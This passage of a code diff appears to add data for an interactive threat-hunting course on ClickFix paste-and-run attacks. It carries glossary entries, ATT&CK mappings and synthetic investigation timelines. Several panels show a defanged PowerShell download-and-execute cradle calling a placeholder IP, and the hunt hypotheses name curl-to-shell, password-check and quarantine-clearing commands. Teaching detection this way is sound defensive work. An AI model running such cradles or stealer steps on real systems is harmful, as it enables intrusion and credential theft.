+const GAPS=[{id:"lure",text:"Find the lure page and everyone who visited it"},{id:"exec",text:"Confirm what the pasted command ran, on every host"},{id:"persist",text:"Enumerate every persistence entry (Run keys, tasks, extensions, Defender exclusions)"},{id:"creds",text:"List every credential and session the payload could have stolen"},{id:"identity",text:"Check identity logs for replayed sessions or new sign-ins"},{id:"variants",text:"Cover the variants RunMRU can't see (Terminal, Explorer, macOS)"},{id:"attrib",text:"Attribute the activity to an actor"}];
+
+const GLOSS=[
+ ["Confirmation bias","Seeking, weighting, or remembering evidence that fits your favored hypothesis while discounting the rest. The #1 analyst failure mode. Counter: actively hunt DISCONFIRMING evidence and run ACH."],
+ ["Anchoring bias","Over-weighting the first impression (first alert, first theory). In ClickFix cases it shows up as 'RunMRU is empty, so it isn't ClickFix.' Counter: generate alternatives before committing; re-derive from the evidence."],
+ ["Availability bias","The case you just read colors everything. After a week of ClickFix alerts, every PowerShell child of Explorer 'looks like' one. Counter: consider base rates (admins run commands from the Run box too) and demand independent corroborators."],
+ ["Base-rate neglect","Ignoring how common the benign explanation is. Counter: ask 'how often is this benign here?' before escalating."],
+ ["ClickFix (paste-and-run)","A social-engineering technique: a fake CAPTCHA, error or 'fix' page copies a command to the clipboard and tells the user to paste and run it. ATT&CK T1204.004, Malicious Copy and Paste. Red Canary called paste-and-run the second most popular initial access vector of 2025, behind only phishing (written-report fact)."],
+ ["RunMRU","HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU, the Run box's history. Microsoft notes it isn't written if the command fails (written-report fact), and variants that use Windows Terminal or the File Explorer address bar don't go through the Run box at all."],
+ ["Infostealer","Malware that takes saved browser passwords, session cookies, wallets and files, then leaves or hands off. Lumma Stealer is the most prolific ClickFix payload in Microsoft's reporting (written-report fact). Cleaning the host doesn't undo the theft."],
+ ["Session-cookie replay","Using a stolen browser session cookie to act as the user without the password or an MFA prompt (ATT&CK T1550.004). The reason stealer cases need session revocation, not only password resets."],
+ ["Structured analytic techniques (SATs)","Methods (ACH, devil's advocate, key-assumptions check, red-teaming your own conclusion) that force rigor and expose bias. From Heuer's 'Psychology of Intelligence Analysis.'"],
+ ["Analysis of Competing Hypotheses (ACH)","List plausible explanations, then seek evidence that DISPROVES each. You're 'done enough' when one survives the decision's evidence need, not when you've piled up confirmation."],
+ ["Think-like-the-attacker","Reasoning from the adversary's goal backward. Used to anticipate and pre-position detections. A hypothesis engine, not a certainty."],
+ ["Distillation","Turning prose (a report or an exec's sentence) into a queryable hunt: behavior (not IOC) → hypothesis → data source → scope → hit/miss."],
+ ["PEAK","Prepare → Execute → Act. Splunk/SURGe (Bianco & Fetterman). Hunt types: Flames (hypothesis), Embers (baseline), Alchemy (model-assisted)."],
+ ["Diamond Model","Adversary, Capability, Infrastructure, Victim. Pivot across edges to find related events."],
+ ["Pyramid of Pain","Indicators ranked by pain-to-adversary: hashes/IPs → domains → artifacts → tools → TTPs. ClickFix lure domains churn daily; the paste-and-run behavior doesn't."],
+ ["F3EAD","Find, Fix, Finish, Exploit, Analyze, Disseminate. The loop that turns findings into intel that feeds the next Find."]
+];
+
+const ATTACK=[
+ ["Execution","User Execution: Malicious Copy and Paste (the ClickFix step itself)","T1204.004"],
+ ["Execution","Command and Scripting Interpreter: PowerShell","T1059.001"],
+ ["Stealth","System Binary Proxy Execution: Mshta","T1218.005"],
+ ["Command and Control","Ingress Tool Transfer (second-stage download)","T1105"],
+ ["Stealth","Obfuscated Files or Information (Base64, hex, string tricks)","T1027"],
+ ["Stealth","Deobfuscate/Decode Files or Information","T1140"],
+ ["Persistence","Boot or Logon Autostart Execution: Registry Run Keys / Startup Folder","T1547.001"],
+ ["Persistence","Scheduled Task/Job: Scheduled Task","T1053.005"],
+ ["Persistence","Software Extensions: Browser Extensions (CrashFix's fake ad blocker)","T1176.001"],
+ ["Stealth","Masquerading: Masquerade Task or Service","T1036.004"],
+ ["Stealth","Disable or Modify Tools (Microsoft Defender exclusions)","T1685"],
+ ["Stealth / Privilege Escalation","Process Injection (stealer into browser processes)","T1055"],
+ ["Credential Access","Credentials from Password Stores: Credentials from Web Browsers","T1555.003"],
+ ["Credential Access","Credentials from Password Stores: Keychain (macOS)","T1555.001"],
+ ["Credential Access","Steal Web Session Cookie","T1539"],
+ ["Lateral Movement / Stealth","Use Alternate Authentication Material: Web Session Cookie","T1550.004"],
+ ["Execution","Command and Scripting Interpreter: Unix Shell (macOS Terminal)","T1059.004"],
+ ["Stealth","Subvert Trust Controls: Gatekeeper Bypass (xattr -c)","T1553.001"]
+];
+const READING=[
+ ["Primary","Microsoft Threat Intelligence — Think before you ClickFix: Analyzing the ClickFix social engineering technique (21 Aug 2025)","https://www.microsoft.com/en-us/security/blog/2025/08/21/think-before-you-clickfix-analyzing-the-clickfix-social-engineering-technique"],
+ ["Primary","Microsoft Threat Intelligence — New ClickFix variant 'CrashFix' deploying Python Remote Access Trojan (5 Feb 2026)","https://www.microsoft.com/en-us/security/blog/2026/02/05/clickfix-variant-crashfix-deploying-python-rat-trojan/"],
+ ["Primary","Red Canary Threat Detection Report — Malicious Copy and Paste","https://redcanary.com/threat-detection-report/techniques/malicious-copy-and-paste/"],
+ ["Secondary","The Hacker News — Microsoft reveals ClickFix campaign using Windows Terminal to deploy Lumma Stealer (Mar 2026; reports Microsoft's 6 Mar 2026 disclosure)","https://thehackernews.com/2026/03/microsoft-reveals-clickfix-campaign.html"],
+ ["Secondary","RH-ISAC — Current ClickFix threat landscape developments (17 Jul 2026)","https://rhisac.org/threat-intelligence/current-clickfix-threat-landscape-developments/"],
+ ["Secondary","Cybersecurity News — ClickFix fake CAPTCHA campaign pre-caching payloads in the browser (5 Oct 2026; cites Microsoft's 3 Oct 2026 post)","https://cybersecuritynews.com/clickfix-fake-captcha-attack/"],
+ ["ATT&CK","MITRE ATT&CK T1204.004 — Malicious Copy and Paste","https://attack.mitre.org/techniques/T1204/004/"],
+ ["Bias","Heuer — Psychology of Intelligence Analysis (CIA, free)","https://www.cia.gov/resources/csi/books-monographs/psychology-of-intelligence-analysis/"],
+ ["Rules","SigmaHQ","https://github.com/SigmaHQ/sigma"],
+ ["Framework","PEAK","https://www.splunk.com/en_us/blog/security/peak-threat-hunting-framework.html"],
+ ["Framework","Diamond Model (paper)","https://apps.dtic.mil/sti/pdfs/ADA586960.pdf"],
+ ["Framework","Pyramid of Pain","https://detect-respond.blogspot.com/2013/03/the-pyramid-of-pain.html"],
+ ["Standard","NIST SP 800-61 Rev.3","https://csrc.nist.gov/pubs/sp/800/61/r3/final"]
+];
+const KIT=[
+ ["must","MITRE ATT&CK","Shared language for TTPs; tag every hunt and log entry.","https://attack.mitre.org/"],
+ ["must","Sysmon","Process lineage (Explorer or Terminal → shell), registry writes (Run keys, RunMRU) and per-process network connections.","https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon"],
+ ["must","Sysinternals Autoruns","Every autostart location in one view; the fastest way to check you found all the persistence.","https://learn.microsoft.com/en-us/sysinternals/downloads/autoruns"],
+ ["must","Sigma (SigmaHQ)","Portable detection rules / ready-made hunts.","https://github.com/SigmaHQ/sigma"],
+ ["must","MISP or OpenCTI","Structured threat-intel DB — where your case log grows up.","https://www.misp-project.org/"],
+ ["good","Atomic Red Team","Red Canary cites Atomic tests that emulate paste-and-run (encoded PowerShell, RunMRU abuse) to validate detections.","https://github.com/redcanaryco/atomic-red-team"],
+ ["good","HEARTH (hypothesis bank)","Community library of PEAK-categorized hunt hypotheses.","https://github.com/THORCollective/HEARTH"],
+ ["good","Heuer — Psychology of Intelligence Analysis","The bias/SAT bible; free from CIA.","https://www.cia.gov/resources/csi/books-monographs/psychology-of-intelligence-analysis/"]
+];
+
+/* ---------- walkthrough steps ----------
+   Provenance key: [report] = written-report fact (Microsoft, Red Canary, RH-ISAC, or the cited news coverage of Microsoft's posts);
+   [inference] = analyst inference; [synthetic] = invented training data (all console panels, hosts, users, IPs, domains). */
+const MS1U="https://www.microsoft.com/en-us/security/blog/2025/08/21/think-before-you-clickfix-analyzing-the-clickfix-social-engineering-technique",MS2U="https://www.microsoft.com/en-us/security/blog/2026/02/05/clickfix-variant-crashfix-deploying-python-rat-trojan/",RCU="https://redcanary.com/threat-detection-report/techniques/malicious-copy-and-paste/",THNU="https://thehackernews.com/2026/03/microsoft-reveals-clickfix-campaign.html",RHU="https://rhisac.org/threat-intelligence/current-clickfix-threat-landscape-developments/",CSNU="https://cybersecuritynews.com/clickfix-fake-captcha-attack/";
+const S=[
+{ phase:"Mission Brief · PEAK Prepare", title:"The user ran it themselves",
+  fw:{kill:"Delivery",nist:"Preparation",peak:"Prepare",pyramid:"Behaviors",diamond:[]}, conf:5, gapsOpen:["lure","exec"],
+  lead:{tag:"tasking",msg:`"Our analysts are closing a lot of 'PowerShell from Explorer' alerts this month, and the reporting says why. Red Canary ranks paste-and-run as the second most popular initial access vector of 2025, behind phishing. Microsoft has published several posts on it since August 2025. Hunt the customer base for it, and SITREP me before anyone isolates anything."`},
+  newConcept:{term:"ClickFix in one paragraph",def:"A web page (compromised site, malvertising, or phishing link) shows a fake CAPTCHA, error or 'fix' message. Hidden JavaScript copies a command to the clipboard; the page tells the user to press Win+R (or Win+X then I, or open Terminal on a Mac), paste and press Enter. The command fetches the next stage. Nothing is downloaded through the browser, so email and web filters often see nothing (all [report], Microsoft Aug 2025)."},
+  scene:`<p>You hunt for an MDR provider serving small businesses. Flip the <strong>Attacker view</strong> on any phase for the operator's likely reasoning, a hypothesis engine, never a certainty. Every console panel is <b>synthetic training data</b>: hosts, users, IPs and domains are invented. The reports describe the technique, not your customers' logs.</p>`,
+  panes:[{app:"case notebook",cls:"note",dr:1,body:`CASE HUNT-PASTE   lead: ClickFix / paste-and-run via ${LEAD_NAME}\nsources: Microsoft (Aug 2025, Feb 2026), Red Canary TDR,\n         RH-ISAC (Jul 2026), coverage of Microsoft's Mar + Oct 2026 posts\nvariants to cover: Run box · Windows Terminal · File Explorer · macOS Terminal\nstatus: PREPARE   provenance: [report] [inference] [synthetic]`}],
+  attacker:{goal:"Code execution on a user's machine without an exploit or an attachment, then credentials, sessions or a foothold.",why:"The user's own action bypasses download scanning and makes the process tree look like a person typing a command.",recon:"Compromised legitimate sites and ads put the lure in front of ordinary browsing (report).",next:"Serve a lure page that copies a command and walks the user through running it."},
+  reason:{obs:"A tasked lead; no customer evidence yet.",ori:"PEAK Prepare: learn the variants, write queryable hypotheses per variant.",rel:{v:"unknown",b:"Many unrelated groups use ClickFix (report, RH-ISAC). Two hits in one week aren't the same campaign until something specific links them."},suf:{lvl:5,gap:"No evidence. You can only hunt.",move:"ADVANCE",mv:"Distill the reports into hunts."}},
+  bias:{risk:"Availability: after a month of these alerts, every PowerShell started from Explorer will look like ClickFix.",counter:"Name the base rate first. Admins and help desks run commands from the Run box daily. The hunt is for the content and what follows it, not the parent alone."},
+  keypoints:["ClickFix is a technique, not a malware family or an actor.","Report facts, analyst inference and synthetic data are labeled throughout."],
+  take:"Scope the hunt by delivery path: Run box, Windows Terminal, File Explorer, macOS Terminal. Each leaves different evidence.",
+  refs:[["Microsoft, Aug 2025",MS1U],["Red Canary TDR",RCU]]
+},
+{ phase:"Phase 0 · Distillation", title:"From 'fake CAPTCHA' to a query",
+  fw:{kill:"Delivery",nist:"Preparation",peak:"Prepare",pyramid:"Behaviors",diamond:[]}, conf:8, gapsOpen:[],
+  lead:{tag:"question",msg:`"One line. What will you actually search for?"`},
+  newConcept:{term:"Distillation (core skill)",def:"Strip prose to a <b>behavior you can query</b>: behavior not IOC, testable hypothesis, data source, scope, hit/miss. Lure domains change daily, so a domain list ages fast. The process tree and command content don't."},
+  scene:`<p>'Users are tricked by fake CAPTCHAs' becomes 'a shell or LOLBin started by explorer.exe or WindowsTerminal.exe, with a URL, a download cradle or encoded content in its command line.'</p>`,
+  panes:[{app:"intel excerpt (paraphrased) [report]",cls:"",dr:1,body:`Microsoft: initiating process is explorer.exe; PowerShell most used\n  (iwr / irm / iex); also mshta, rundll32, wscript, curl, msiexec\nRed Canary: examine full command lines for IEX, wget, curl,\n  mshta, regsvr32, certutil -decode and Base64; watch shells and\n  terminals spawning unexpected children`},{app:"exec what-if [synthetic]",cls:"note",dr:1,body:`Customer practice manager: "Can't you just block\n the CAPTCHA sites?"`}],
+  attacker:{why:"Defenders often block domains after the fact; new lure pages are cheap.",weakness:"Whatever the lure looks like, the user still has to paste a command that starts a shell.",next:"Rotate lure pages and wording; keep the paste step."},
+  decision:{prompt:"Best-distilled hunt?",options:[
+    {text:"Block the lure domains listed in the reports",correct:false,feedback:"Those domains are retired by the time you read them. You stopped at the bottom of the Pyramid of Pain."},
+    {text:"Alert on every PowerShell process",correct:false,feedback:"No baseline, unusable volume."},
+    {text:"explorer.exe or WindowsTerminal.exe (or Terminal on a Mac) starting a shell or LOLBin whose command line holds a URL, a download cradle or encoded content, on a user's desktop session",correct:true,feedback:"Yes. Keyed on lineage plus content, queryable in EDR/Sysmon, and it covers the Run box and Terminal paths. The exec question distills to the same hunt."}]},
+  crit:"The lure is the part attackers change most. The paste step is the part they can't skip (analyst inference).",
+  keypoints:["Hunt the paste, not the page.","Lineage alone is base-rate trouble; lineage plus content is a lead."],
+  take:"Hunt: interactive shell or LOLBin from explorer.exe / WindowsTerminal.exe with a URL, cradle or encoded content; then what it created in the next minutes.",
+  refs:[["Microsoft, Aug 2025",MS1U],["Red Canary TDR",RCU]]
+},
+{ phase:"Phase 1 · PEAK Execute", title:"One hypothesis per delivery path",
+  fw:{kill:"Delivery",nist:"Detection & Analysis",peak:"Execute",pyramid:"Behaviors",diamond:[]}, conf:12, gapsOpen:["variants"],
+  newConcept:{term:"Hypotheses with data sources",def:"Each hypothesis names its evidence. The Run box leaves RunMRU; Windows Terminal and the File Explorer address bar don't use it; macOS needs its own telemetry."},
+  scene:`<p>Five queryable hypotheses.</p>`,
+  panes:[{app:"hunt console — hypotheses [synthetic]",cls:"",dr:1,body:`<span class="c"># H1 Run box</span> <span class="hi">explorer.exe -> powershell|mshta|cmd|curl|msiexec</span> with URL/cradle/encoded  [Sysmon 1 / EDR]\n<span class="c"># H2 RunMRU</span> new RunMRU value holding a LOLBin, a URL or CAPTCHA wording  [Sysmon 13 / registry]\n<span class="c"># H3 Terminal</span> <span class="hi">WindowsTerminal.exe -> powershell</span> with encoded or hex content  [Sysmon 1 / EDR]\n<span class="c"># H4 follow-on</span> within 10 min: <span class="r">new Run key / task / Defender exclusion / extension</span>  [EDR]\n<span class="c"># H5 macOS</span> Terminal -> curl | sh, <span class="r">dscl -authonly</span>, <span class="r">xattr -c</span>  [macOS EDR]`}],
+  attacker:{why:"Every new path (Terminal, Explorer address bar) exists because defenders started watching the last one (inference).",weakness:"All paths still end in a shell running attacker content.",next:"Move users from the Run box to Terminal when Run-box detections improve."},
+  reason:{obs:"Five hypotheses, each with a data source.",ori:"PEAK Execute. Pyramid: behaviors.",rel:{v:"unknown",b:"Pre-data. Linkage keys: host, user, lineage, time, lure domain, payload hash, C2."},suf:{lvl:12,gap:"Untested.",move:"ADVANCE",mv:"Run them across the customer base."}},
+  decision:{prompt:"Which hypothesis is weakest ON ITS OWN?",options:[
+    {text:"H2 — RunMRU entries",correct:true,feedback:"Right. It only covers the Run box, isn't written if the command fails (Microsoft), and the Terminal and Explorer variants skip it. Great corroborator, poor sole detector."},
+    {text:"H1 — Explorer starting a shell with a cradle",correct:false,feedback:"That's the core signal for the most common path."},
+    {text:"H4 — persistence within minutes",correct:false,feedback:"It's a follow-on signal, and it's what turns a suspicious command into a confirmed compromise."}]},
+  keypoints:["An empty RunMRU is not an all-clear.","Write the data source next to every hypothesis."],
+  take:"H1 + H3 + H5 find the paste on each platform; H2 corroborates the Run-box path; H4 confirms the payload landed.",
+  refs:[["Microsoft, Aug 2025",MS1U],["Coverage of Microsoft's Terminal campaign",THNU]]
+},
+{ phase:"Phase 2 · Triage (Run box)", title:"A front-desk PC pastes a cradle",
+  fw:{kill:"Exploitation",nist:"Detection & Analysis",peak:"Execute",pyramid:"Tools / TTPs",diamond:["V","C"]}, conf:30, gapsOpen:["persist"], gapsClose:["exec"],
+  newConcept:{term:"RunMRU as corroboration",def:"Microsoft points to RunMRU entries that contain LOLBin names, IPs, unusual domains or fake CAPTCHA strings, and to explorer.exe as the parent (report)."},
+  scene:`<p>H1 hits on ACO-FRONT-02 at a synthetic customer, Alder Creek Orthodontics.</p>`,
+  panes:[{app:"EDR process tree [synthetic]",cls:"",dr:1,body:`10:14:07 explorer.exe\n  └─ <span class="hi">powershell.exe -w h -c "iwr hxxp://203.0.113.45/v.txt -UseB | iex"</span>   user=frontdesk1\n       └─ net: 203.0.113.45:80 (first seen today)`},{app:"registry [synthetic]",cls:"",dr:1,body:`HKCU\\...\\Explorer\\RunMRU  a = powershell.exe -w h -c "iwr hxxp://203.0.113.45/v.txt -UseB | iex"  <span class="r"># Verification ID: 482-117 I am not a robot</span>`},{app:"browser history [synthetic]",cls:"note",dr:1,body:`10:12 news.alder-local.example (compromised page)\n10:13 "Verify you are human" overlay`}],
+  attacker:{why:"The comment after the command shows on screen as the 'verification' text, so the user sees something reassuring in the Run box (inference from Microsoft's description of fake CAPTCHA strings).",weakness:"The pasted text lands in RunMRU exactly as typed.",next:"Pull the stealer, set a Run key, read the browser's saved credentials."},
+  reason:{obs:"Explorer → hidden PowerShell with a download cradle; matching RunMRU entry with CAPTCHA wording; lure page in history.",ori:"Paste-and-run confirmed on this host. Pyramid: TTP.",rel:{v:"linked",b:"Same host, same user, same minute, and the RunMRU text matches the command line exactly: three independent keys."},suf:{lvl:30,gap:"What ran next, and what it touched.",move:"PIVOT",mv:"Follow the child processes and file/registry writes for the next 10 minutes."}},
+  decision:{prompt:"The EDR blocked the PowerShell download on a second host with the same RunMRU text. Close that one?",options:[
+    {text:"Yes, the EDR blocked it",correct:false,feedback:"Check what else ran. Microsoft notes payloads are often staged; a block on one stage doesn't tell you the user didn't try again, or that a second command didn't succeed."},
+    {text:"Check the host's process tree and RunMRU for other entries, confirm nothing else ran, then close with the evidence in the note",correct:true,feedback:"Yes. Verify the block was complete before closing. If nothing ran, it's a true positive with no compromise, and you still tell the customer."},
+    {text:"Reimage it to be safe",correct:false,feedback:"Out of proportion if nothing ran, and you'd destroy the evidence that would tell you."}]},
+  logcue:"Log the full command line, the RunMRU value, the lure URL and the time. The lure URL is your scope key for every other customer.",
+  keypoints:["RunMRU confirms the Run-box path; the process tree confirms execution.","A blocked first stage still needs a check for a second attempt."],
+  take:"Confirm ClickFix by lineage + command content + RunMRU; then follow the children.",
+  refs:[["Microsoft, Aug 2025",MS1U]]
+},
+{ phase:"Phase 3 · Payload + persistence", title:"It took the cookies, then set a Run key",
+  fw:{kill:"Installation",nist:"Detection & Analysis",peak:"Execute",pyramid:"Tools / TTPs",diamond:["V","C","I"]}, conf:45, gapsOpen:["creds","identity"],
+  newConcept:{term:"Stealers change the clean-up",def:"Microsoft lists infostealers (Lumma most prolific), remote access trojans and loaders as ClickFix payloads (report). When a stealer read the browser's stores, the user's passwords and session cookies have to be treated as stolen."},
+  scene:`<p>You pull the next ten minutes on ACO-FRONT-02.</p>`,
+  panes:[{app:"EDR timeline [synthetic]",cls:"",dr:1,body:`10:14:12 powershell.exe wrote %APPDATA%\\WinSync\\ws.exe  (unsigned, first seen fleet-wide)\n10:15:40 HKCU\\...\\CurrentVersion\\Run\\<span class="hi">WinSync</span> = ...\\WinSync\\ws.exe\n10:16:02 ws.exe opened Chrome <span class="r">Login Data</span> and <span class="r">Cookies</span>\n10:16:09 ws.exe POST to 198.51.100.77:443 (1.8 MB)`}],
+  attacker:{why:"Credentials and live sessions are worth more than the machine (inference).",weakness:"A Run value in HKCU and a file in AppData are easy to find with Autoruns.",next:"Use the stolen sessions from attacker infrastructure before anyone revokes them."},
+  reason:{obs:"Unsigned payload, HKCU Run persistence, browser credential and cookie access, outbound upload.",ori:"Installation + credential access. Diamond: victim, capability, infrastructure.",rel:{v:"linked",b:"Same process lineage from the pasted PowerShell to ws.exe."},suf:{lvl:45,gap:"Which accounts had saved passwords or live sessions in that browser.",move:"PIVOT",mv:"Ask the customer which apps frontdesk1 uses; pull identity logs."}},
+  bias:{risk:"Tunnel vision on the endpoint: the host is the thing that alerted, so the host gets all the attention.",counter:"Ask what left the host. The upload at 10:16:09 means the case now includes identity."},
+  decision:{prompt:"What does 'eradicated' require here?",options:[
+    {text:"Remove the Run value and ws.exe",correct:false,feedback:"Necessary, not sufficient. The cookies already left."},
+    {text:"Remove the Run value and ws.exe, reset every password saved in that browser, and revoke the user's sessions",correct:true,feedback:"Yes. Host clean-up plus credential and session clean-up."},
+    {text:"Reimage the PC",correct:false,feedback:"It removes the host foothold but does nothing about the stolen sessions."}]},
+  logcue:"Log the payload path and hash, the Run value name, the C2 IP, and which credential stores were read.",
+  keypoints:["A stealer case has two scopes: the host and the identities.","Upload size and time help you tell the customer what probably left."],
+  take:"ClickFix + stealer = remove persistence AND reset passwords AND revoke sessions.",
+  refs:[["Microsoft, Aug 2025",MS1U]]
+},
+{ phase:"Phase 4 · Identity", title:"The session comes back from a hosting IP",
+  fw:{kill:"Actions on Objectives",nist:"Detection & Analysis",peak:"Execute",pyramid:"Tools / TTPs",diamond:["A","I","V"]}, conf:55, gapsClose:["identity"],
+  newConcept:{term:"Why MFA didn't stop it",def:"A replayed session cookie carries the earlier MFA result with it (ATT&CK T1550.004). Identity logs show it as a sign-in that satisfied MFA from the token, from an unfamiliar IP, often reusing the session ID (analyst inference about how it appears in logs)."},
+  scene:`<p>The EDR quarantined ws.exe at 10:40. You check identity logs for frontdesk1 anyway.</p>`,
+  panes:[{app:"identity sign-ins [synthetic]",cls:"",dr:1,body:`10:52 frontdesk1  billing portal + M365   IP 192.0.2.141 (hosting provider)\n      MFA: <span class="r">satisfied by claim in the token</span>   session ID = the one issued 08:03 to ACO-FRONT-02\n10:55 new inbox rule "." : messages containing "invoice" -> RSS Feeds`}],
+  attacker:{why:"Billing and invoice mail is where payment fraud starts (inference).",weakness:"The session ID ties the sign-in to the infected PC's earlier session.",next:"Hide replies about invoices, then send changed payment details."},
+  reason:{obs:"Same session ID from a hosting IP, no MFA prompt, a mail-hiding rule three minutes later.",ori:"Session replay after cookie theft. ACH below.",rel:{v:"linked",b:"Session ID matches the infected host's session; timing follows the cookie theft at 10:16."},suf:{lvl:55,gap:"What else the session did.",move:"CONTAIN",mv:"Revoke sessions and reset now; investigate after."}},
+  bias:{risk:"Confirmation: you expect the stealer story, so you stop looking for other explanations.",counter:"Run ACH: password spray? VPN egress? A second phished credential? Then look for the evidence that would kill each."},
+  decision:{prompt:"ACH: which evidence best rules OUT a password spray?",options:[
+    {text:"The sign-in came from a hosting provider",correct:false,feedback:"Sprays come from hosting providers too. It doesn't separate the hypotheses."},
+    {text:"MFA was satisfied by a token claim and the session ID matches the infected PC's session",correct:true,feedback:"Yes. A spray produces a new password sign-in and an MFA prompt; a reused session ID with no prompt fits cookie replay."},
+    {text:"An inbox rule was created",correct:false,feedback:"That happens after either kind of takeover."}]},
+  logcue:"Log the session ID, the replay IP, the MFA detail and the inbox rule. These link the host case to the identity case.",
+  keypoints:["Cleaning the PC at 10:40 didn't revoke the session stolen at 10:16.","A reused session ID with a token-satisfied MFA claim points to replay."],
+  take:"Close stealer cases only after sessions are revoked and passwords reset for every account the browser held.",
+  refs:[["ATT&CK T1550.004","https://attack.mitre.org/techniques/T1550/004/"]]
+},
+{ phase:"Phase 5 · Triage (Windows Terminal)", title:"RunMRU is empty, and it's still ClickFix",
+  fw:{kill:"Installation",nist:"Detection & Analysis",peak:"Execute",pyramid:"Tools / TTPs",diamond:["V","C"]}, conf:60, gapsOpen:[], gapsClose:["variants"],
+  newConcept:{term:"The Terminal path",def:"Microsoft disclosed a campaign (6 Mar 2026, activity from February) that told users to press Win+X then I, which opens Windows Terminal, and paste a hex-encoded, XOR-compressed command. It used a renamed 7-Zip, scheduled tasks and Microsoft Defender exclusions, and injected Lumma into Chrome and Edge. Microsoft said it bypasses detections built for Run-box abuse (report, via The Hacker News)."},
+  scene:`<p>H3 hits on ACO-BILL-01. H2 found nothing on this host.</p>`,
+  panes:[{app:"EDR timeline [synthetic]",cls:"",dr:1,body:`10:22:11 WindowsTerminal.exe -> <span class="hi">powershell.exe -c "$h='7e2a91c4...(3,912 hex chars)';..."</span>\n10:22:19 wrote %LOCALAPPDATA%\\Temp\\q81.zip + k7.exe (<span class="r">renamed 7-Zip</span>, valid signature)\n10:22:31 <span class="r">Defender exclusion</span> added for %LOCALAPPDATA%\\Packages\\svcrt\n10:22:40 scheduled task \\SvcRuntimeCheck created\n10:23:05 msedge.exe memory written by a process from ...\\svcrt\nRunMRU: no new entry`}],
+  attacker:{why:"Moving the paste from the Run box to Terminal sidesteps RunMRU-based detection (report) and Terminal looks like admin work (report).",weakness:"WindowsTerminal.exe starting PowerShell with a long hex string is rare for normal users.",next:"Inject into the browser to read credentials from inside a trusted process."},
+  reason:{obs:"Terminal → encoded PowerShell → renamed archiver → Defender exclusion → task → browser injection; no RunMRU.",ori:"ClickFix via Terminal (report-matching behavior).",rel:{v:"unknown",b:"Same technique as ACO-FRONT-02, but different lure path, payload and infrastructure so far. Same technique ≠ same campaign."},suf:{lvl:60,gap:"Whether these two hosts share a lure or C2.",move:"PIVOT",mv:"Compare lure URLs, payload hashes and C2 across both."}},
+  bias:{risk:"Anchoring: 'no RunMRU entry, so not ClickFix' would have closed this.",counter:"Re-derive from the evidence you have, not from the first detection you built."},
+  decision:{prompt:"Which artifact here would most likely survive the attacker's next change?",options:[
+    {text:"The task name \\SvcRuntimeCheck",correct:false,feedback:"Names change per build."},
+    {text:"WindowsTerminal.exe starting PowerShell with a long encoded or hex argument, followed by a Defender exclusion within minutes",correct:true,feedback:"Yes. Behavior chains survive renames."},
+    {text:"The hash of k7.exe",correct:false,feedback:"It's a legitimate, signed 7-Zip binary under a new name. The hash is benign by itself."}]},
+  logcue:"Log the Terminal path explicitly. Your case log needs a field for which delivery path was used.",
+  keypoints:["Detect the Terminal path on WindowsTerminal.exe lineage and content.","A Defender exclusion added by a non-admin tool is a high-value follow-on signal."],
+  take:"Cover every paste path: Run box (RunMRU + lineage), Terminal (WindowsTerminal.exe lineage), Explorer, macOS.",
+  refs:[["Coverage of Microsoft's Terminal campaign (Mar 2026)",THNU]]
+},
+{ phase:"Phase 6 · Triage (CrashFix)", title:"The browser crashes, then offers a fix",
+  fw:{kill:"Installation",nist:"Detection & Analysis",peak:"Execute",pyramid:"Tools / TTPs",diamond:["V","C","I"]}, conf:65, gapsOpen:[],
+  newConcept:{term:"CrashFix",def:"Microsoft (5 Feb 2026): an ad for an ad blocker leads to a fake extension that later crashes the browser and shows a 'CrashFix' warning. The pasted command copies finger.exe to a temp name and uses it to fetch PowerShell. On domain-joined hosts it installs a portable Python package and a Python RAT, persisting through a Run key and, in a later version, a scheduled task with a Windows-sounding name that runs every 5 minutes (report)."},
+  scene:`<p>An alert on ACO-OPS-03 (domain-joined) looks unrelated at first: repeated browser crashes.</p>`,
+  panes:[{app:"EDR timeline [synthetic]",cls:"",dr:1,body:`09:30 browser extension installed (ad blocker, from an ad)\n09:41 browser crashed 3 times; "run this fix" window\n09:44 cmd.exe copied <span class="hi">finger.exe</span> to %TEMP%\\fn.exe, ran it against 192.0.2.66\n09:47 HKCU Run "PyRuntime" -> pythonw.exe agent.pyw\n09:52 task "\\WinHealthSync": %APPDATA%\\pyrt\\svc.exe agent.pyw every 5 min (svc.exe = renamed python.exe)\n09:55 svc.exe -> nltest /domain_trusts ; whoami`}],
+  attacker:{why:"Crashing the browser creates a believable reason to run a 'fix' (inference).",weakness:"finger.exe making outbound connections is almost never legitimate on a modern desktop (inference).",next:"Domain discovery from the foothold (report: nltest, whoami, net use)."},
+  reason:{obs:"Fake extension, crash lure, finger.exe abuse, two persistence entries, domain discovery.",ori:"CrashFix-pattern intrusion on a domain-joined host.",rel:{v:"unknown",b:"A third delivery story in one customer. Treat as separate until infrastructure or payload links them."},suf:{lvl:65,gap:"Every persistence entry on this host and whether the extension is on other hosts.",move:"PIVOT",mv:"Autoruns-style sweep of the host; fleet search for the extension ID."}},
+  decision:{prompt:"How many things must be removed from ACO-OPS-03?",options:[
+    {text:"One: the scheduled task",correct:false,feedback:"The Run value would start the RAT at the next logon."},
+    {text:"Two: the task and the Run value",correct:false,feedback:"The extension that started it all is still installed."},
+    {text:"At least four: the extension, the Run value, the task, and the %APPDATA%\\pyrt folder, plus a block on outbound finger (TCP 79)",correct:true,feedback:"Yes. Microsoft recommends restricting finger egress (report)."}]},
+  logcue:"Log both persistence entries and the extension. A case log that lists only one invites a reinfection.",
+  keypoints:["Count persistence before you remove any of it.","Browser extensions are persistence too (T1176.001)."],
+  take:"Find every foothold: extension, Run key, task, files. Then remove them all in one change window.",
+  refs:[["Microsoft, Feb 2026",MS2U]]
+},
+{ phase:"Phase 7 · Triage (macOS)", title:"A Mac asks for the user's password",
+  fw:{kill:"Installation",nist:"Detection & Analysis",peak:"Execute",pyramid:"Tools / TTPs",diamond:["V","C","I"]}, conf:70, gapsOpen:[],
+  newConcept:{term:"The macOS path",def:"Microsoft describes an Atomic Stealer (AMOS) ClickFix chain: the pasted command repeatedly prompts for the system password, checks it with <code>dscl . -authonly</code>, stores it in /tmp, downloads a payload to /tmp with curl, runs <code>sudo -S xattr -c</code> to clear the quarantine attribute, makes it executable and launches it (report)."},
+  scene:`<p>H5 hits on ACO-MAC-02, the office manager's Mac.</p>`,
